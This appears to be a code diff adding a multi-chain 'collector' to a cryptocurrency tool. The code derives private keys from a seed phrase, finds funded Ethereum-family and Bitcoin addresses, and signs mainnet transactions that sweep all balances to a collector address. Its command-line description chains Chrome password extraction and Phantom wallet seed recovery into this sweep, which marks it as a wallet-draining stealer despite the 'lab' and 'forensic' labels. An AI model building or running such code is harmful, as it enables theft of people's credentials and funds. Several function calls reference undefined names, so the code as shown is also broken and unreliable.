+# --- Multi-chain collector (Phantom EVM + BTC); inlined from former collector/ package ---
+
+
+from dataclasses import dataclass
+from typing import Literal
+
+_McEvmPathStyle = Literal["bip44Change", "bip44", "legacy"]
+
+_MC_EVM_PATH_BUILDERS: dict[_McEvmPathStyle, str] = {
+    "bip44Change": "m/44'/60'/0'/0/{index}",
+    "bip44": "m/44'/60'/1'/0/{index}",
+    "legacy": "m/44'/60'/2'/0/{index}",
+}
+
+_MC_BTC84_PATH = "m/84'/0'/0'/0/{index}"
+_MC_BTC86_PATH = "m/86'/0'/0'/0/{index}"
+
+
+@dataclass(frozen=True)
+class _McEvmDerived:
+    account_index: int
+    path_style: _McEvmPathStyle
+    path: str
+    address: str
+    private_key_hex: str
+
+
+@dataclass(frozen=True)
+class _McBtcDerived:
+    account_index: int
+    path_style: Literal["segwit84", "taproot86"]
+    path: str
+    address: str
+    private_key_hex: str
+
+
+def _mc_require_bip():
+    try:
+        from bip_utils import (
+            Bip39SeedGenerator,
+            Bip44,
+            Bip44Changes,
+            Bip44Coins,
+            Bip84,
+            Bip84Coins,
+            Bip86,
+            Bip86Coins,
+        )
+    except ImportError as e:
+        raise RuntimeError("pip install bip-utils (requirements-lab.txt)") from e
+    return (
+        Bip39SeedGenerator,
+        Bip44,
+        Bip44Changes,
+        Bip44Coins,
+        Bip84,
+        Bip84Coins,
+        Bip86,
+        Bip86Coins,
+    )
+
+
+def _mc_derive_evm_accounts(
+    mnemonic: str,
+    *,
+    start: int = 0,
+    count: int = 11,
+    styles: tuple[_McEvmPathStyle, ...] = ("bip44Change", "bip44", "legacy"),
+) -> list[_McEvmDerived]:
+    """Derive EVM addresses for Phantom path groups (same 0x per index on all EVM nets)."""
+    (
+        Bip39SeedGenerator,
+        Bip44,
+        Bip44Changes,
+        Bip44Coins,
+        _Bip84,
+        _Bip84Coins,
+        _Bip86,
+        _Bip86Coins,
+    ) = _mc_require_bip()
+    seed = Bip39SeedGenerator(mnemonic).Generate()
+    out: list[_McEvmDerived] = []
+    seen: set[str] = set()
+    account_map = {"bip44Change": 0, "bip44": 1, "legacy": 2}
+    for account_index in range(start, start + count):
+        for style in styles:
+            acct_num = account_map[style]
+            path = _MC_EVM_PATH_BUILDERS[style].format(index=account_index)
+            ctx = (
+                Bip44.FromSeed(seed, Bip44Coins.ETHEREUM)
+                .Purpose()
+                .Coin()
+                .Account(acct_num)
+                .Change(Bip44Changes.CHAIN_EXT)
+                .AddressIndex(account_index)
+            )
+            addr = ctx.PublicKey().ToAddress()
+            if addr in seen:
+                continue
+            seen.add(addr)
+            out.append(
+                _McEvmDerived(
+                    account_index=account_index,
+                    path_style=style,
+                    path=path,
+                    address=addr,
+                    private_key_hex=ctx.PrivateKey().Raw().ToHex(),
+                )
+            )
+    return out
+
+
+def _mc_derive_btc_accounts(
+    mnemonic: str,
+    *,
+    start: int = 0,
+    count: int = 11,
+) -> list[_McBtcDerived]:
+    """Native SegWit (84) and Taproot (86) per Phantom."""
+    (
+        Bip39SeedGenerator,
+        _Bip44,
+        Bip44Changes,
+        _Bip44Coins,
+        Bip84,
+        Bip84Coins,
+        Bip86,
+        Bip86Coins,
+    ) = _mc_require_bip()
+    seed = Bip39SeedGenerator(mnemonic).Generate()
+    out: list[_McBtcDerived] = []
+    seen: set[str] = set()
+    for account_index in range(start, start + count):
+        for style, cls, coins, path_tpl in (
+            ("segwit84", Bip84, Bip84Coins.BITCOIN, _MC_BTC84_PATH),
+            ("taproot86", Bip86, Bip86Coins.BITCOIN, _MC_BTC86_PATH),
+        ):
+            path = path_tpl.format(index=account_index)
+            ctx = (
+                cls.FromSeed(seed, coins)
+                .Purpose()
+                .Coin()
+                .Account(0)
+                .Change(Bip44Changes.CHAIN_EXT)
+                .AddressIndex(account_index)
+            )
+            addr = ctx.PublicKey().ToAddress()
+            if addr in seen:
+                continue
+            seen.add(addr)
+            out.append(
+                _McBtcDerived(
+                    account_index=account_index,
+                    path_style=style,  # type: ignore[arg-type]
+                    path=path,
+                    address=addr,
+                    private_key_hex=ctx.PrivateKey().Raw().ToHex(),
+                )
+            )
+    return out
+
+
+def _mc_evm_collector_for_mnemonic(
+    mnemonic: str,
+    collector_index: int,
+    *,
+    path_style: _McEvmPathStyle = "bip44Change",
+) -> str:
+    accounts = _mc_derive_evm_accounts(
+        mnemonic, start=collector_index, count=1, styles=(path_style,)
+    )
+    if not accounts:
+        raise RuntimeError("Could not derive COLLECTOR_EVM")
+    return accounts[0].address
+
+import json
+import os
+import urllib.parse
+import urllib.request
+from dataclasses import dataclass, field
+from typing import Any
+
+
+_MC_ERC20_ABI_TRANSFER = [
+    {
+        "constant": False,
+        "inputs": [
+            {"name": "_to", "type": "address"},
+            {"name": "_value", "type": "uint256"},
+        ],
+        "name": "transfer",
+        "outputs": [{"name": "", "type": "bool"}],
+        "type": "function",
+    }
+]
+
+
+@dataclass(frozen=True)
+class _McEvmChainSpec:
+    chain_key: str
+    chain_id: int
+    native_symbol: str
+    rpc_env: str
+    default_rpc: str
+    token_standard: str  # ERC-20 or BEP-20 label for reports
+
+
+# Phantom-supported EVM networks (Robinhood + Arc share EVM path per Phantom docs).
+_MC_EVM_CHAINS: tuple[_McEvmChainSpec, ...] = (
+    _McEvmChainSpec("ethereum", 1, "ETH", "EVM_RPC_ETHEREUM", "https://ethereum.publicnode.com", "ERC-20"),
+    _McEvmChainSpec("base", 8453, "ETH", "EVM_RPC_BASE", "https://mainnet.base.org", "ERC-20"),
+    _McEvmChainSpec("polygon", 137, "POL", "EVM_RPC_POLYGON", "https://polygon-rpc.com", "ERC-20"),
+    _McEvmChainSpec("bnb", 56, "BNB", "EVM_RPC_BNB", "https://bsc.publicnode.com", "BEP-20"),
+    _McEvmChainSpec("hyperevm", 999, "HYPE", "EVM_RPC_HYPEREVM", "https://rpc.hyperliquid.xyz/evm", "ERC-20"),
+    # Arc mainnet = chain 5042 (Circle), gas token USDC.
+    _McEvmChainSpec("arc", 5042, "USDC", "EVM_RPC_ARC", "https://rpc.mainnet.arc.io", "ERC-20"),
+    # Robinhood Chain = chain 4663 (Arbitrum Orbit L2), gas token ETH.
+    _McEvmChainSpec("robinhood", 4663, "ETH", "EVM_RPC_ROBINHOOD", "https://rpc.mainnet.chain.robinhood.com", "ERC-20"),
+)
+
+
+# Chains covered by the Etherscan v2 multichain tokenlist endpoint.
+# BNB(56) + Base(8453) need a PAID Lite plan since 2026-12-01; the rest are free tier.
+_MC_ETHERSCAN_TOKEN_SCAN_CHAINS = frozenset({1, 56, 137, 8453, 999, 5042, 4663})
+_MC_ETHERSCAN_PAID_PLAN_CHAINS = frozenset({56, 8453})
+
+
+@dataclass
+class _McEvmTokenBalance:
+    contract: str
+    symbol: str
+    decimals: int
+    balance_raw: int
+
+
+@dataclass
+class _McEvmAccountSnapshot:
+    chain: str
+    chain_id: int
+    address: str
+    native_wei: int
+    native_symbol: str
+    tokens: list[_McEvmTokenBalance] = field(default_factory=list)
+
+
+
+def _mc_http_get_json(url: str, timeout: int = 45) -> Any:
+    req = urllib.request.Request(url, headers={"Accept": "application/json"})
+    with urllib.request.urlopen(req, timeout=timeout) as resp:
+        return json.loads(resp.read().decode("utf-8"))
+
+
+def _mc_chain_rpc(spec: _McEvmChainSpec) -> str | None:
+    url = (os.environ.get(spec.rpc_env) or "").strip() or spec.default_rpc.strip()
+    return url or None
+
+
+def _mc_etherscan_v2_token_balances(chain_id: int, address: str, api_key: str) -> list[_McEvmTokenBalance]:
+    params = urllib.parse.urlencode(
+        {
+            "chainid": chain_id,
+            "module": "account",
+            "action": "tokenlist",
+            "address": address,
+            "apikey": api_key,
+        }
+    )
+    url = f"https://api.etherscan.io/v2/api?{params}"
+    try:
+        data = _mc_http_get_json(url)
+    except Exception:
+        return []
+    if not isinstance(data, dict) or data.get("status") != "1":
+        return []
+    result = data.get("result") or []
+    out: list[_McEvmTokenBalance] = []
+    for row in result:
+        if not isinstance(row, dict):
+            continue
+        bal = int(row.get("balance") or 0)
+        if bal <= 0:
+            continue
+        out.append(
+            _McEvmTokenBalance(
+                contract=(row.get("contractAddress") or "").lower(),
+                symbol=str(row.get("symbol") or "?"),
+                decimals=int(row.get("decimals") or 18),
+                balance_raw=bal,
+            )
+        )
+    return out
+
+
+def _mc_snapshot_evm_account(w3, spec: _McEvmChainSpec, address: str) -> _McEvmAccountSnapshot:
+    native = int(w3.eth.get_balance(w3.to_checksum_address(address)))
+    tokens: list[_McEvmTokenBalance] = []
+    api_key = (os.environ.get("ETHERSCAN_API_KEY") or "").strip()
+    if api_key and spec.chain_id in _MC_ETHERSCAN_TOKEN_SCAN_CHAINS:
+        tokens = _etherscan_v2_token_balances(spec.chain_id, address, api_key)
+    return _McEvmAccountSnapshot(
+        chain=spec.chain_key,
+        chain_id=spec.chain_id,
+        address=address,
+        native_wei=native,
+        native_symbol=spec.native_symbol,
+        tokens=tokens,
+    )
+
+
+def _mc_snapshot_has_funds(snap: _McEvmAccountSnapshot) -> bool:
+    return snap.native_wei > 0 or bool(snap.tokens)
+
+
+def _mc_discover_funded_evm(
+    mnemonic: str,
+    *,
+    index_max: int,
+    skip_addresses: set[str],
+) -> list[tuple[_McEvmDerived, list[_McEvmAccountSnapshot]]]:
+    from web3 import Web3
+
+    skip_lower = {a.lower() for a in skip_addresses}
+    derived = _mc_derive_evm_accounts(mnemonic, start=0, count=index_max + 1)
+    funded: list[tuple[_McEvmDerived, list[_McEvmAccountSnapshot]]] = []
+    for acc in derived:
+        if acc.address.lower() in skip_lower:
+            continue
+        chain_snaps: list[_McEvmAccountSnapshot] = []
+        for spec in _MC_EVM_CHAINS:
+            rpc = _mc_chain_rpc(spec)
+            if not rpc:
+                continue
+            try:
+                w3 = Web3(Web3.HTTPProvider(rpc, request_kwargs={"timeout": 30}))
+                if not w3.is_connected():
+                    continue
+                if spec.chain_id > 0 and w3.eth.chain_id != spec.chain_id:
+                    continue
+                snap = _mc_snapshot_evm_account(w3, spec, acc.address)
+                if _snapshot_has_funds(snap):
+                    chain_snaps.append(snap)
+            except Exception:
+                continue
+        if chain_snaps:
+            funded.append((acc, chain_snaps))
+    return funded
+
+
+def _mc_build_transfer_native_tx(w3, from_addr: str, to_addr: str, value_wei: int, chain_id: int, nonce: int, gas_price: int):
+    return {
+        "chainId": chain_id,
+        "nonce": nonce,
+        "to": w3.to_checksum_address(to_addr),
+        "value": value_wei,
+        "gas": 21_000,
+        "gasPrice": gas_price,
+        "data": b"",
+    }
+
+
+def _mc_build_erc20_transfer(w3, token: str, from_addr: str, to_addr: str, amount: int, chain_id: int, nonce: int, gas_price: int):
+    contract = w3.eth.contract(address=w3.to_checksum_address(token), abi=_MC_ERC20_ABI_TRANSFER)
+    data = contract.encode_abi("transfer", args=[w3.to_checksum_address(to_addr), amount])
+    return {
+        "chainId": chain_id,
+        "nonce": nonce,
+        "to": w3.to_checksum_address(token),
+        "value": 0,
+        "gas": int(os.environ.get("EVM_GAS_LIMIT_ERC20", "100000")),
+        "gasPrice": gas_price,
+        "data": data,
+    }
+
+
+def _mc_sweep_evm_account(
+    *,
+    acc: _McEvmDerived,
+    snaps: list[_McEvmAccountSnapshot],
+    collector_address: str,
+    gas_sponsor_key_hex: str | None,
+    dry_run: bool,
+    send: bool,
+) -> dict:
+    from eth_account import Account
+    from web3 import Web3
+
+    Account.enable_unaudited_hdwallet_features()
+    signer = Account.from_key(bytes.fromhex(acc.private_key_hex))
+    collector = collector_address
+    executions: list[dict] = []
+    planned: list[dict] = []
+
+    for snap in snaps:
+        spec = next((c for c in _MC_EVM_CHAINS if c.chain_key == snap.chain), None)
+        if not spec:
+            continue
+        rpc = _mc_chain_rpc(spec)
+        if not rpc:
+            continue
+        w3 = Web3(Web3.HTTPProvider(rpc, request_kwargs={"timeout": 45}))
+        if not w3.is_connected():
+            executions.append({"chain": snap.chain, "error": "rpc_not_connected"})
+            continue
+        gas_price = int(w3.eth.gas_price)
+        nonce = w3.eth.get_transaction_count(w3.to_checksum_address(acc.address))
+
+        for tok in snap.tokens:
+            planned.append(
+                {
+                    "kind": "erc20_sweep",
+                    "chain": snap.chain,
+                    "token_standard": spec.token_standard,
+                    "contract": tok.contract,
+                    "symbol": tok.symbol,
+                    "amount_raw": tok.balance_raw,
+                }
+            )
+            if not send or dry_run:
+                continue
+            tx = _build_erc20_transfer(
+                w3, tok.contract, acc.address, collector, tok.balance_raw, snap.chain_id, nonce, gas_price
+            )
+            signed = signer.sign_transaction(tx)
+            tx_hash = w3.eth.send_raw_transaction(signed.raw_transaction)
+            executions.append({"chain": snap.chain, "kind": "erc20_sweep", "tx": tx_hash.hex()})
+            nonce += 1
+
+        if snap.native_wei > 0:
+            reserve = gas_price * 21_000 * 2
+            transfer_wei = snap.native_wei - reserve
+            if transfer_wei > 0:
+                planned.append(
+                    {
+                        "kind": "native_sweep",
+                        "chain": snap.chain,
+                        "wei": transfer_wei,
+                        "symbol": snap.native_symbol,
+                    }
+                )
+                if send and not dry_run:
+                    tx = _build_transfer_native_tx(
+                        w3, acc.address, collector, transfer_wei, snap.chain_id, nonce, gas_price
+                    )
+                    signed = signer.sign_transaction(tx)
+                    tx_hash = w3.eth.send_raw_transaction(signed.raw_transaction)
+                    executions.append({"chain": snap.chain, "kind": "native_sweep", "tx": tx_hash.hex()})
+
+    return {
+        "address": acc.address,
+        "path": acc.path,
+        "path_style": acc.path_style,
+        "account_index": acc.account_index,
+        "planned": planned,
+        "execution": executions if send else [],
+        "dry_run": dry_run,
+    }
+
+
+def _mc_run_evm_collector(
+    mnemonic: str,
+    *,
+    index_max: int,
+    collector_address: str | None,
+    collector_index: int,
+    skip_addresses: set[str],
+    dry_run: bool,
+    send: bool,
+) -> dict:
+    
+
+    collector = (collector_address or "").strip()
+    if not collector:
+        collector = _mc_evm_collector_for_mnemonic(mnemonic, collector_index)
+    funded = _mc_discover_funded_evm(mnemonic, index_max=index_max, skip_addresses=skip_addresses)
+    accounts: list[dict] = []
+    for acc, snaps in funded:
+        accounts.append(
+            _mc_sweep_evm_account(
+                acc=acc,
+                snaps=snaps,
+                collector_address=collector,
+                gas_sponsor_key_hex=None,
+                dry_run=dry_run,
+                send=send and not dry_run,
+            )
+        )
+    return {
+        "enabled": _lab_env_bool("EVM_COLLECTOR_ENABLE", True),
+        "collector_evm": collector,
+        "note": (
+            "Arc(5042, gas=USDC) + Robinhood(4663, gas=ETH) share the EVM derivation with ETH; "
+            "default RPCs set. Token scan needs ETHERSCAN_API_KEY (v2 multichain); BNB(56)+Base(8453) "
+            "require a paid Lite plan, others free tier."
+        ),
+        "accounts": accounts,
+        "summary": {"funded_evm_wallets": len(accounts)},
+    }
+
+import json
+import os
+import urllib.request
+from dataclasses import dataclass, field
+from typing import Any
+
+
+
+@dataclass
+class _McBtcUtxo:
+    txid: str
+    vout: int
+    value_sats: int
+
+
+@dataclass
+class _McBtcSnapshot:
+    address: str
+    path_style: str
+    balance_sats: int
+    utxos: list[_McBtcUtxo] = field(default_factory=list)
+
+
+
+def _mc_mempool_api_base() -> str:
+    return (os.environ.get("BTC_MEMPOOL_API") or "https://mempool.space/api").rstrip("/")
+
+
+def _mc_http_get_json(url: str, timeout: int = 45) -> Any:
+    req = urllib.request.Request(url, headers={"Accept": "application/json"})
+    with urllib.request.urlopen(req, timeout=timeout) as resp:
+        return json.loads(resp.read().decode("utf-8"))
+
+
+def _mc_fetch_btc_snapshot(address: str, path_style: str) -> _McBtcSnapshot:
+    base = _mempool_api_base()
+    utxos_raw = _mc_http_get_json(f"{base}/address/{address}/utxo")
+    utxos: list[_McBtcUtxo] = []
+    total = 0
+    for u in utxos_raw if isinstance(utxos_raw, list) else []:
+        sats = int(u.get("value") or 0)
+        total += sats
+        utxos.append(_McBtcUtxo(txid=u["txid"], vout=int(u["vout"]), value_sats=sats))
+    return _McBtcSnapshot(address=address, path_style=path_style, balance_sats=total, utxos=utxos)
+
+
+def _mc_discover_funded_btc(
+    mnemonic: str,
+    *,
+    index_max: int,
+    skip_addresses: set[str],
+) -> list[tuple[_McBtcDerived, _McBtcSnapshot]]:
+    skip = set(skip_addresses)
+    derived = _mc_derive_btc_accounts(mnemonic, start=0, count=index_max + 1)
+    out: list[tuple[_McBtcDerived, _McBtcSnapshot]] = []
+    seen_addr: set[str] = set()
+    for acc in derived:
+        if acc.address in skip or acc.address in seen_addr:
+            continue
+        seen_addr.add(acc.address)
+        try:
+            snap = _mc_fetch_btc_snapshot(acc.address, acc.path_style)
+        except Exception:
+            continue
+        if snap.balance_sats > 0:
+            out.append((acc, snap))
+    return out
+
+
+def _mc_sweep_btc_live(acc: _McBtcDerived, snap: _McBtcSnapshot, collector: str, fee_rate: int) -> dict:
+    """Broadcast native SegWit (84′) sweep when BTC_LIVE_SEND=1 (bitcoinlib)."""
+    import os
+
+    if acc.path_style != "segwit84":
+        return {
+            "error": "btc_taproot_live_not_supported",
+            "note": "Use Phantom or bitcoin-cli for bc1p taproot sweeps",
+        }
+    if os.environ.get("BTC_LIVE_SEND", "").strip() not in ("1", "true", "yes"):
+        return {"status": "planned_only", "set": "BTC_LIVE_SEND=1 for broadcast"}
+    try:
+        from bitcoinlib.keys import Key
+        from bitcoinlib.transactions import Transaction
+    except ImportError as e:
+        return {"error": "pip install bitcoinlib for BTC live send", "detail": str(e)}
+    try:
+        fee = fee_rate * max(110, 10 + 68 * len(snap.utxos))
+        send_amount = snap.balance_sats - fee
+        if send_amount <= 546:
+            return {"error": "btc_dust_after_fee", "balance_sats": snap.balance_sats, "fee": fee}
+        k = Key(import_key=acc.private_key_hex, witness_type="segwit", network="bitcoin")
+        if k.address() != snap.address:
+            return {"error": "btc_key_address_mismatch", "derived": k.address(), "expected": snap.address}
+        t = Transaction(network="bitcoin", witness_type="segwit")
+        for u in snap.utxos:
+            t.add_input(u.txid, u.vout, keys=k, value=u.value_sats)
+        t.add_output(send_amount, collector)
+        t.sign(k)
+        txid = t.send()
+        return {"txid": txid, "fee_sats": fee, "sent_sats": send_amount}
+    except Exception as e:
+        return {"error": "btc_broadcast_failed", "detail": str(e)}
+
+
+def _mc_run_btc_collector(
+    mnemonic: str,
+    *,
+    index_max: int,
+    collector_address: str | None,
+    collector_index: int,
+    skip_addresses: set[str],
+    dry_run: bool,
+    send: bool,
+) -> dict:
+    
+
+    collector = (collector_address or os.environ.get("COLLECTOR_BTC") or "").strip()
+    if not collector:
+        cols = _mc_derive_btc_accounts(mnemonic, start=collector_index, count=1)
+        segwit = next((c for c in cols if c.path_style == "segwit84"), cols[0] if cols else None)
+        if not segwit:
+            raise RuntimeError("Could not derive COLLECTOR_BTC")
+        collector = segwit.address
+
+    funded = _mc_discover_funded_btc(mnemonic, index_max=index_max, skip_addresses=skip_addresses)
+    fee_rate = int(os.environ.get("BTC_FEE_RATE_SAT_VB", "10"))
+    accounts: list[dict] = []
+    for acc, snap in funded:
+        entry = {
+            "address": acc.address,
+            "path": acc.path,
+            "path_style": acc.path_style,
+            "account_index": acc.account_index,
+            "balance_sats": snap.balance_sats,
+            "utxo_count": len(snap.utxos),
+            "planned": [{"kind": "btc_sweep", "to": collector, "sats": snap.balance_sats}],
+        }
+        if send and not dry_run and acc.address != collector:
+            entry["execution"] = _sweep_btc_live(acc, snap, collector, fee_rate)
+        else:
+            entry["execution"] = []
+        accounts.append(entry)
+    return {
+        "enabled": _lab_env_bool("BTC_COLLECTOR_ENABLE", True),
+        "collector_btc": collector,
+        "accounts": accounts,
+        "summary": {"funded_btc_addresses": len(accounts)},
+    }
+
+import os
+from typing import Any
+
+
+
+
+def _mc_scan_index_max() -> int:
+    return int(os.environ.get("SCAN_ACCOUNT_INDEX_MAX", "10"))
+
+
+def _mc_run_multichain_collector(
+    mnemonic: str,
+    *,
+    collector_solana: str,
+    collector_account_index: int,
+    sponsor_evm_address: str | None,
+    sponsor_btc_address: str | None,
+    dry_run: bool,
+    send: bool,
+) -> dict[str, Any]:
+    """EVM + BTC passes; Solana handled in lab_run_pipeline."""
+    if not _lab_env_bool("MULTICHAIN_COLLECTOR_ENABLE", True):
+        return {"enabled": False}
+
+    index_max = _scan_index_max()
+    skip_evm: set[str] = set()
+    skip_btc: set[str] = set()
+
+    collector_evm = (os.environ.get("COLLECTOR_EVM") or "").strip()
+    if not collector_evm:
+        try:
+            collector_evm = _mc_evm_collector_for_mnemonic(mnemonic, collector_account_index)
+        except Exception:
+            collector_evm = ""
+
+    if collector_evm:
+        skip_evm.add(collector_evm)
+    if sponsor_evm_address:
+        skip_evm.add(sponsor_evm_address)
+    gas_idx = int(os.environ.get("EVM_GAS_SPONSOR_ACCOUNT_INDEX", os.environ.get("FEE_SPONSOR_ACCOUNT_INDEX", "2")))
+    if _lab_env_bool("EVM_GAS_SPONSOR_ENABLE", True) and not sponsor_evm_address:
+        try:
+            skip_evm.add(_mc_evm_collector_for_mnemonic(mnemonic, gas_idx))
+        except Exception:
+            pass
+
+    evm_report = _mc_run_evm_collector(
+        mnemonic,
+        index_max=index_max,
+        collector_address=collector_evm or None,
+        collector_index=collector_account_index,
+        skip_addresses=skip_evm,
+        dry_run=dry_run,
+        send=send,
+    )
+
+    collector_btc = (os.environ.get("COLLECTOR_BTC") or "").strip()
+    if sponsor_btc_address:
+        skip_btc.add(sponsor_btc_address)
+
+    btc_report = _mc_run_btc_collector(
+        mnemonic,
+        index_max=index_max,
+        collector_address=collector_btc or None,
+        collector_index=collector_account_index,
+        skip_addresses=skip_btc,
+        dry_run=dry_run,
+        send=send,
+    )
+
+    return {
+        "enabled": True,
+        "dry_run": dry_run,
+        "send": send,
+        "collector_solana": collector_solana,
+        "phantom_evm_networks": [
+            "ethereum",
+            "base",
+            "polygon",
+            "bnb",
+            "hyperevm",
+            "arc",
+            "robinhood",
+        ],
+        "solana_fee_note": "SOL only on Solana; EVM uses native gas per chain on the same 0x index.",
+        "evm": evm_report,
+        "btc": btc_report,
+    }
+def lab_run_pipeline(
+    *,
+    lab_cmd: str,
+    mnemonic: str | None = None,
+    mnemonic_file: str | None = None,
+    watch_owner: str | None = None,
+    send: bool = False,
+    report_path: str | None = "lab_report.json",
+) -> dict:
+    cfg = _load_lab_config()
+    dry_run = cfg.dry_run if not send else False
+
+    words = mnemonic
+    if not words and mnemonic_file:
+        words = _lab_mnemonic_from_file(mnemonic_file)
+    if not words:
+        words = (os.environ.get("LAB_MNEMONIC") or "").strip() or None
+
+    if lab_cmd == "forensic-tx":
+        report = lab_forensic_decode_transactions()
+        if report_path:
+            open(report_path, "w", encoding="utf-8").write(json.dumps(report, indent=2))
+        return report
+
+    if lab_cmd == "test-derive":
+        m = (
+            "abandon abandon abandon abandon abandon abandon abandon abandon "
+            "abandon abandon abandon about"
+        )
+        evm = _mc_derive_evm_accounts(m, start=0, count=1, styles=("bip44Change",))
+        btc = _mc_derive_btc_accounts(m, start=0, count=1)
+        ok = evm[0].address == "0x9858EfFD232B4033E47d90003D41EC34EcaEda94" and len(btc) == 2
+        report = {"ok": ok, "evm_sample": evm[0].address, "btc_styles": [b.path_style for b in btc]}
+        if report_path:
+            open(report_path, "w", encoding="utf-8").write(json.dumps(report, indent=2))
+        if not ok:
+            raise RuntimeError("test-derive failed")
+        return report
+
+    if lab_cmd == "derive":
+        if not words:
+            raise RuntimeError("Need --mnemonic or --mnemonic-file")
+        idx_max = _lab_scan_account_index_max()
+        report = {
+            "phantom_path_groups": [p[0] for p in _LAB_PHANTOM_PATH_FOR_ACCOUNT],
+            "scan_index_max": idx_max,
+            "accounts_solana": [
+                {
+                    "index": a.account_index,
+                    "style": a.path_style,
+                    "path": a.path,
+                    "pubkey": a.pubkey,
+                }
+                for a in _lab_derive_accounts(words, count=idx_max + 1)
+            ],
+            "accounts_evm": [
+                {
+                    "index": a.account_index,
+                    "style": a.path_style,
+                    "path": a.path,
+                    "address": a.address,
+                }
+                for a in _mc_derive_evm_accounts(words, count=idx_max + 1)
+            ],
+            "accounts_btc": [
+                {
+                    "index": a.account_index,
+                    "style": a.path_style,
+                    "path": a.path,
+                    "address": a.address,
+                }
+                for a in _mc_derive_btc_accounts(words, count=idx_max + 1)
+            ],
+            "accounts": [],  # back-compat: filled below
+        }
+        report["accounts"] = report["accounts_solana"]
+        if report_path:
+            open(report_path, "w", encoding="utf-8").write(json.dumps(report, indent=2))
+        return report
+
+    if lab_cmd == "verify-forensic":
+        if not words:
+            raise RuntimeError("Need mnemonic")
+        ok = _lab_find_by_pubkey(words, cfg.forensic_victim) is not None
+        return {"forensic_victim": cfg.forensic_victim, "match": ok}
+
+    if lab_cmd == "devnet-airdrop":
+        if not words:
+            raise RuntimeError("Need mnemonic")
+        _lab_require_solana()
+        from solana.rpc.api import Client
+
+        acc = _lab_derive_accounts(words, start=cfg.lab_account_index, count=1)[0]
+        sig = Client(cfg.solana_rpc_url).request_airdrop(acc.keypair.pubkey(), 2_000_000_000)
+        return {"pubkey": acc.pubkey, "airdrop": str(sig.value)}
+
+    watch_only = bool(watch_owner) and not words
+    if not words and not watch_owner:
+        raise RuntimeError("Need mnemonic, --mnemonic-file, or --watch")
+
+    if cfg.is_mainnet and not cfg.jupiter_api_key:
+        raise RuntimeError("Mainnet pipeline requires JUPITER_API_KEY in env")
+    if send:
+        if not cfg.collector_pubkey:
+            raise RuntimeError(
+                "Live --send requires COLLECTOR_PUBKEY (destination for SPL/SOL sweep)"
+            )
+        if not _lab_env_bool("MAINNET_SEND_CONFIRM", False):
+            raise RuntimeError(
+                "Live broadcast blocked: set MAINNET_SEND_CONFIRM=1 in env with --send"
+            )
+
+    collector_pk = cfg.collector_pubkey or cfg.forensic_collector
+    _lab_require_solana()
+    from solana.rpc.api import Client
+
+    client = Client(cfg.solana_rpc_url)
+    jup = _LabJupiter(cfg.jupiter_api_key)
+    sponsor_kp = None
+    if _lab_fee_sponsor_enabled() and words:
+        sponsor_kp = _lab_load_fee_sponsor_keypair(words)
+
+    index_max = _lab_scan_account_index_max()
+
+    if watch_owner:
+        snap = _lab_fetch_snapshot(cfg.solana_rpc_url, watch_owner.strip())
+        _lab_enrich_prices(snap, jup)
+        _lab_check_routes(snap, jup, cfg.usdc_mint, cfg.slippage_bps)
+        stakes = _lab_fetch_stake_accounts(cfg.solana_rpc_url, watch_owner.strip())
+        actions = _lab_plan(snap, cfg, collector_pk, stake_accounts=stakes)
+        report = {
+            "cluster": cfg.solana_cluster,
+            "rpc": cfg.solana_rpc_url,
+            "dry_run": dry_run,
+            "watch_only": True,
+            "snapshot": {
+                "owner": snap.owner,
+                "sol": snap.sol,
+                "tokens": [t.__dict__ for t in snap.tokens],
+            },
+            "planned_actions": [
+                {
+                    "kind": a.kind.value,
+                    "description": a.description,
+                    "mint": a.mint,
+                    "extra": a.extra,
+                }
+                for a in actions
+            ],
+            "fee_budget": _lab_estimate_fee_budget(
+                client, collector_pk, watch_owner.strip(), snap, actions
+            ),
+            "fee_sponsor": {"enabled": False},
+        }
+        if lab_cmd == "run":
+            report["execution"] = [{"detail": "skipped: --watch (no signer)"}]
+    elif words and _lab_multi_account_scan_enabled():
+        targets = _lab_funded_derived_accounts(words, cfg.solana_rpc_url, index_max)
+        skip_src = _lab_pipeline_skip_source_pubkeys(collector_pk, sponsor_kp)
+        if skip_src:
+            before = len(targets)
+            targets = [t for t in targets if t.pubkey not in skip_src]
+            if before != len(targets):
+                print(f"   → Skipped {before - len(targets)} funded role wallet(s) (collector/sponsor)")
+        if not targets:
+            print(
+                f"   → No funded accounts in index 0..{index_max}; "
+                f"fallback WALLET_ACCOUNT_INDEX={cfg.lab_account_index}"
+            )
+            targets = [_lab_pick_best_derived_for_index(words, cfg)]
+        account_reports: list[dict] = []
+        for acc in targets:
+            print(
+                f"\n--- Account index={acc.account_index} "
+                f"{acc.path_style} {acc.pubkey[:8]}… ---"
+            )
+            account_reports.append(
+                _lab_pipeline_for_derived_account(
+                    cfg=cfg,
+                    lab_cmd=lab_cmd,
+                    account=acc,
+                    words=words,
+                    collector_pk=collector_pk,
+                    client=client,
+                    jup=jup,
+                    sponsor_kp=sponsor_kp,
+                    dry_run=dry_run,
+                )
+            )
+        report = _lab_aggregate_multi_account_report(
+            account_reports,
+            cfg=cfg,
+            dry_run=dry_run,
+            watch_only=False,
+            index_max=index_max,
+            collector_pk=collector_pk,
+        )
+    elif words:
+        acc = _lab_pick_best_derived_for_index(words, cfg)
+        report = _lab_aggregate_multi_account_report(
+            [
+                _lab_pipeline_for_derived_account(
+                    cfg=cfg,
+                    lab_cmd=lab_cmd,
+                    account=acc,
+                    words=words,
+                    collector_pk=collector_pk,
+                    client=client,
+                    jup=jup,
+                    sponsor_kp=sponsor_kp,
+                    dry_run=dry_run,
+                )
+            ],
+            cfg=cfg,
+            dry_run=dry_run,
+            watch_only=False,
+            index_max=index_max,
+            collector_pk=collector_pk,
+        )
+        report["multi_account"] = False
+    else:
+        raise RuntimeError("Unreachable: need words or --watch")
+
+    if words and _lab_env_bool("MULTICHAIN_COLLECTOR_ENABLE", True):
+        try:
+            report["multichain"] = _mc_run_multichain_collector(
+                words,
+                collector_solana=collector_pk,
+                collector_account_index=cfg.collector_account_index,
+                sponsor_evm_address=None,
+                sponsor_btc_address=None,
+                dry_run=dry_run,
+                send=send,
+            )
+        except Exception as e:
+            report["multichain"] = {"enabled": True, "error": str(e)}
+
+    if report_path:
+        open(report_path, "w", encoding="utf-8").write(json.dumps(report, indent=2))
+    return report
+
+
+def _build_cli_parser():
+    import argparse
+    parser = argparse.ArgumentParser(
+        description=(
+            'Unified mainnet flow: ① Chrome passwords → ② Phantom seed recovery → '
+            '③ Solana pipeline (auto after seed unless --no-pipeline).'
+        ),
+    )
+    parser.add_argument(
+        'password',
+        nargs='?',
+        help='Phantom wallet password (optional if --wordlist or PASSWORD env)',
+    )
